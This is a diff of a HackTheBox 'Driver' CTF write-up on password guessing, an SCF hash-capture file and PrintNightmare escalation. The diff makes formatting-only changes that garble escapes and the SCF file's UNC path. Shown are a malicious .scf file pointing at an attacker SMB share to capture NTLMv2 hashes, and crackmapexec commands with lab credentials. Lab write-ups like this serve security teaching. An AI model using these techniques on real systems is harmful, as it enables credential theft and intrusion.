@@ -1,4 +1,4 @@
----
+﻿---
 description: >-
   Driver HackTheBox Easy Windows machine writeup covering Password Guessing, SCF
   Malicious File, and Print Spooler Local privilege escalation (PrintNightmare)
@@ -33,7 +33,7 @@ layout:
 
 * Password Guessing
 * SCF Malicious File
-* Print Spooler Local Privilege Escalation (PrintNightmare) \[CVE-2021-1675]
+* Print Spooler Local Privilege Escalation (PrintNightmare) /[CVE-2021-1675]
 {% endhint %}
 
 ## Reconnaissance:
@@ -105,7 +105,7 @@ Creating a malicious `.scf` file to capture a user's NTLMv2 when it opens:
 ```
 [Shell]
 Command=2
-IconFile=\\10.10.14.7\smbFolder\pentestlab.ico
+IconFile=//10.10.14.7/smbFolder/pentestlab.ico
 [Taskbar]
 Command=ToggleDesktop
 ```
@@ -140,7 +140,7 @@ crackmapexec smb 10.10.10.106 -u 'tony' -p 'liltony'
 
 <figure><img src="../../../.gitbook/assets/image (2368).png" alt=""><figcaption></figcaption></figure>
 
-\*\* WinRM\*\* connection with CrackMapExec:
+/*/* WinRM/*/* connection with CrackMapExec:
 
 ```bash
 crackmapexec winrm 10.10.11.106 -u 'tony' -p 'liltony'
@@ -196,7 +196,7 @@ Transfer of tool **winPEASx64.exe** to victim machine:
 
 <figure><img src="../../../.gitbook/assets/image (1181).png" alt=""><figcaption></figcaption></figure>
 
-## **Exploitation de PrintNightmare \[CVE-2021-1675] :**
+## **Exploitation de PrintNightmare /[CVE-2021-1675] :**
 
 A vulnerable **spoolsv** process is detected, listening on a TCP port.
 
